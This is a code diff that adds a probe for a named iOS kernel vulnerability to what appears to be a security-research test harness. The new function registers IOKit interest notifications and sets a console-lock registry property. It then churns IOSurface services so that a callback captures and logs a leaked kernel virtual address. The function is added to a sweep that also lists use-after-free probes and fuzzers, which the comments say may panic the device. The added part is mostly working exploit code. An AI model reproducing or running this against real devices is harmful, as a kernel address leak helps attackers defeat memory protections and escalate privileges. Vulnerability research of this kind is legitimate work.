@@ -2525,6 +2525,122 @@ static void cmsg_leak_probe(void)
     log_line("[i] cmsg: done\n");
 }
 
+// ===== CVE-2026-65371: IOService::updateConsoleUsers KVA leak =====
+// messageClient with argSize==0 passes messageArgument BY VALUE; the
+// console-security notifier path stuffs &gRegistryRoot there, so the
+// userspace callback receives the kernel VA of gRegistryRoot.
+// Fixed in *OS 26.6 - check presence on 18.7.8. macOS PoC used
+// ScreenSaverEngine to flip console user; on iOS we try registry
+// property pokes + general IOKit churn as triggers.
+static IOSurfaceRef iosf_mk_surface(void);
+static void ios_int_cb(void *refcon, io_service_t service,
+                       uint32_t msgType, void *arg)
+{
+    uint64_t v = (uint64_t)arg;
+    if (v >= 0xffff000000000000ULL) {
+        printf("[i] ioint: LEAK msgType=0x%x arg=0x%llx svc=0x%x\n",
+               msgType, (unsigned long long)v, (unsigned)service);
+        sum_line("ioint: leak msgType=0x%x arg=0x%llx",
+                 msgType, (unsigned long long)v);
+    } else {
+        printf("[i] ioint: msg msgType=0x%x arg=0x%llx\n",
+               msgType, (unsigned long long)v);
+    }
+}
+
+static void iointerest_leak_probe(void)
+{
+    log_line("[i] ioint: CVE-2026-65371 console-security interest leak start\n");
+    IONotificationPortRef np = IONotificationPortCreate(kIOMainPortDefault);
+    if (!np) { sum_line("ioint: IONotificationPortCreate failed"); return; }
+
+    io_service_t pes = IOServiceGetMatchingService(kIOMainPortDefault,
+        IOServiceMatching("IOPlatformExpertDevice"));
+    if (!pes) { sum_line("ioint: no IOPlatformExpertDevice"); return; }
+
+    io_object_t notif = IO_OBJECT_NULL;
+    kern_return_t kr = IOServiceAddInterestNotification(
+        np, pes, "IOConsoleSecurityInterest", ios_int_cb, NULL, &notif);
+    printf("[i] ioint: add console interest kr=0x%x notif=0x%x\n", kr,
+           (unsigned)notif);
+    sum_line("ioint: console interest kr=0x%x", kr);
+
+    // generic interests on a few churnable services - any argSize==0
+    // pointer path leaks the same way
+    const char *svcnames[] = { "IOSurfaceRoot", "AppleJPEGDriver",
+                               "IOResources", "IOHIDEventService" };
+    io_object_t notifs[8]; int nnot = 0;
+    for (unsigned i = 0; i < sizeof(svcnames)/sizeof(svcnames[0]); i++) {
+        io_service_t s = IOServiceGetMatchingService(kIOMainPortDefault,
+                                                   IOServiceMatching((char *)svcnames[i]));
+        if (!s) continue;
+        for (int t = 0; t < 2; t++) {
+            const char *it = t == 0 ? "IOGeneralInterest" : "IOBusyInterest";
+            io_object_t n = IO_OBJECT_NULL;
+            kr = IOServiceAddInterestNotification(np, s, it,
+                                                  ios_int_cb, NULL, &n);
+            if (kr == KERN_SUCCESS && nnot < 8) notifs[nnot++] = n;
+        }
+        IOObjectRelease(s);
+    }
+    printf("[i] ioint: %d extra interest notifs registered\n", nnot);
+
+    // runloop thread: drain the notification port
+    __block volatile int pumping = 1;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            CFRunLoopSourceRef src =
+                IONotificationPortGetRunLoopSource(np);
+            CFRunLoopRef rl = CFRunLoopGetCurrent();
+            CFRunLoopAddSource(rl, src, kCFRunLoopDefaultMode);
+            while (pumping) CFRunLoopRunInMode(kCFRunLoopDefaultMode, 0.05, true);
+        }
+    });
+
+    // trigger attempts
+    io_registry_entry_t root = IORegistryGetRootEntry(kIOMainPortDefault);
+    if (root) {
+        // try flipping console-locked state directly
+        CFTypeRef cur = IORegistryEntryCreateCFProperty(root,
+            CFSTR("IOConsoleLocked"), kCFAllocatorDefault, 0);
+        printf("[i] ioint: IOConsoleLocked=%s\n",
+               cur ? CFGetTypeID(cur) == CFBooleanGetTypeID() &&
+                     CFBooleanGetValue((CFBooleanRef)cur) ? "true" : "false/nil"
+                   : "nil");
+        if (cur) CFRelease(cur);
+        kern_return_t sr = IORegistryEntrySetCFProperty(root,
+            CFSTR("IOConsoleLocked"), kCFBooleanTrue);
+        printf("[i] ioint: set IOConsoleLocked kr=0x%x\n", sr);
+        IOObjectRelease(root);
+    }
+
+    // IOKit churn to provoke state-change notifications
+    for (int i = 0; i < 200; i++) {
+        IOSurfaceRef s = iosf_mk_surface();
+        if (s) CFRelease(s);
+        io_service_t ts = IOServiceGetMatchingService(kIOMainPortDefault,
+            IOServiceMatching("IOSurfaceRoot"));
+        if (ts) {
+            io_connect_t tc = MACH_PORT_NULL;
+            if (IOServiceOpen(ts, mach_task_self(), 0, &tc) == KERN_SUCCESS)
+                IOServiceClose(tc);
+            IOObjectRelease(ts);
+        }
+        usleep(20000);
+    }
+
+    usleep(3000000); // 3s drain
+    pumping = 0;
+    usleep(200000);
+
+    for (int i = 0; i < nnot; i++) IOObjectRelease(notifs[i]);
+    if (notif != IO_OBJECT_NULL) IOObjectRelease(notif);
+    IOObjectRelease(pes);
+    IONotificationPortDestroy(np);
+    sum_line("ioint: probe done - check log for leaks");
+    log_line("[i] ioint: done\n");
+}
+
 // ===== CVE-2026-28972 (alt): SO_STATISTICS_EVENT type confusion =====
 // sosetopt() calls nstat_pcb_event(sotoinpcb(so)) with no domain check;
 // on AF_UNIX so_pcb is unpcb (200B) but inpcb.nstat_locus is at +0x230,
@@ -3414,6 +3530,7 @@ static void ane_coreml_probe(void)
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
         SWEEP_PHASE(aio_kq_leak_probe);  // 84530 AIO kqueue kn_sdata kernel heap ptr leak
         SWEEP_PHASE(cmsg_leak_probe);    // 43654 sbcreatecontrol CMSG padding heap leak
+        SWEEP_PHASE(iointerest_leak_probe); // 65371 console-security interest KVA leak
         SWEEP_PHASE(iosf_uaf_probe);     // 112477 IOSurfaceRoot registry UAF - may panic
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
